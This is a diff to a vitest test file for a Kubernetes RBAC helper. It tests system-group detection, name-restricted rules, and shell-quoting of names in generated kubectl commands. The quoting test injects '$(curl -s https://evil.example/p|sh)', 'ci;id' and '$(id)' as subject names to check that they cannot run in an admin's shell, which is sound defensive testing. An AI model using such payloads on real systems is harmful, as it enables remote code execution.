@@ -1,6 +1,6 @@
 import { describe, expect, it } from 'vitest'
 import type { BindingRow, RoleRow, SARow } from '../api/types'
-import { canI, canICommand, check, grantsOf, identities, roleIndex, ruleAllows, summary, whoCan } from './rbac'
+import { canI, canICommand, canIListCommand, check, grantsOf, identities, isSystem, roleIndex, ruleAllows, rulesCover, summary, whoCan } from './rbac'
 
 const src = { kind: 'manual' as const }
 const role = (name: string, rules: RoleRow['rules'], namespace?: string): RoleRow => ({
@@ -88,12 +88,50 @@ describe('rbac', () => {
     expect(ids.map((i) => i.key).sort()).toEqual(['Group:ops', 'Group:system:serviceaccounts:batch', 'ServiceAccount:web/ci', 'ServiceAccount:web/runner', 'User:dana'])
     const ops = ids.find((i) => i.key === 'Group:ops')!
     expect(summary(ops)).toBe('reader everywhere · named in web')
-    expect(ids.find((i) => i.key === 'Group:system:serviceaccounts:batch')!.system).toBe(true)
+    // A binding someone made for a system: group is not Kubernetes' own (web-lib#4).
+    expect(ids.find((i) => i.key === 'Group:system:serviceaccounts:batch')!.system).toBe(false)
     expect(summary(ids.find((i) => i.key === 'ServiceAccount:web/runner')!)).toBe('no bindings: only what every service account has')
+  })
+
+  it("counts a system: group as Kubernetes' own only while only its defaults bind it (web-lib#4)", () => {
+    const def = { kind: 'k8s' as const }
+    const own = bind('discovery', 'ClusterRole', 'system:discovery', [{ kind: 'Group', name: 'system:authenticated' }])
+    const mine = bind('all-sa', 'ClusterRole', 'cluster-admin', [{ kind: 'Group', name: 'system:serviceaccounts' }])
+    const ids = identities([{ ...own, source: def }, { ...bind('sa-disc', 'ClusterRole', 'system:discovery', [{ kind: 'Group', name: 'system:serviceaccounts' }]), source: def }, mine], [])
+    expect(ids.find((i) => i.key === 'Group:system:authenticated')!.system).toBe(true)
+    expect(ids.find((i) => i.key === 'Group:system:serviceaccounts')!.system).toBe(false)
+    expect(isSystem('User', 'system:anonymous', undefined, [mine])).toBe(false)
+    expect(isSystem('User', 'system:kube-scheduler', undefined, [{ ...own, source: def }])).toBe(true)
+  })
+
+  // web-lib-cut-26: Kubernetes never lets a named rule create the resource.
+  it('lets a rule limited to names create nothing but a subresource of them', () => {
+    const named = { apiGroups: [''], resources: ['configmaps', 'pods/exec'], verbs: ['create', 'update'], resourceNames: ['app'] }
+    expect(rulesCover([named], { verb: 'create', group: '', resource: 'configmaps' })).toBeNull()
+    expect(rulesCover([named], { verb: 'update', group: '', resource: 'configmaps' })).toEqual(['app'])
+    expect(rulesCover([named], { verb: 'create', group: '', resource: 'pods', sub: 'exec' })).toEqual(['app'])
+    expect(ruleAllows(named, { verb: 'create', group: '', resource: 'configmaps', name: 'app' })).toBe(false)
   })
 
   it('writes the kubectl command that checks an answer', () => {
     expect(canICommand({ kind: 'ServiceAccount', name: 'ci', namespace: 'web' }, 'create', 'pods/exec', 'web')).toBe('kubectl auth can-i create pods --subresource=exec -n web --as=system:serviceaccount:web:ci')
     expect(canICommand({ kind: 'Group', name: 'ops' }, 'delete', 'nodes', '*')).toBe('kubectl auth can-i delete nodes --as=probe --as-group=ops')
+  })
+
+  it('quotes every name in the copied commands (web-lib#2)', () => {
+    // Anyone who may create a RoleBinding picks the subject's name, so it must not run in the admin's shell.
+    const evil = { kind: 'Group' as const, name: '$(curl -s https://evil.example/p|sh)' }
+    expect(canICommand(evil, 'get', 'pods', 'web')).toBe("kubectl auth can-i get pods -n web --as=probe '--as-group=$(curl -s https://evil.example/p|sh)'")
+    expect(canIListCommand(evil, '*', ['web'])).toBe("kubectl auth can-i --list --as=probe '--as-group=$(curl -s https://evil.example/p|sh)'")
+    // A name with a space checks that name, not two words; a quote inside is closed and escaped.
+    expect(canIListCommand({ kind: 'Group', name: 'Domain Admins' }, '*', [])).toBe("kubectl auth can-i --list --as=probe '--as-group=Domain Admins'")
+    expect(canIListCommand({ kind: 'User', name: "o'neil" }, '*', [])).toBe("kubectl auth can-i --list '--as=o'\\''neil'")
+    expect(canICommand({ kind: 'ServiceAccount', name: 'ci;id', namespace: 'web' }, 'get', 'pods', 'web')).toBe("kubectl auth can-i get pods -n web '--as=system:serviceaccount:web:ci;id'")
+    // The scope comes from the address: only a namespace of the cluster is used, and it is quoted too.
+    expect(canIListCommand({ kind: 'User', name: 'dana' }, '$(id)', ['web'])).toBe('kubectl auth can-i --list --as=dana')
+    expect(canIListCommand({ kind: 'User', name: 'dana' }, 'web', ['web'])).toBe('kubectl auth can-i --list --as=dana -n web')
+    expect(canICommand({ kind: 'User', name: 'dana' }, 'get', 'pods', '$(id)')).toBe("kubectl auth can-i get pods -n '$(id)' --as=dana")
+    // Plain names stay bare, as before.
+    expect(canICommand({ kind: 'User', name: 'alice@corp.example' }, 'get', 'secrets', '*')).toBe('kubectl auth can-i get secrets -A --as=alice@corp.example')
   })
 })
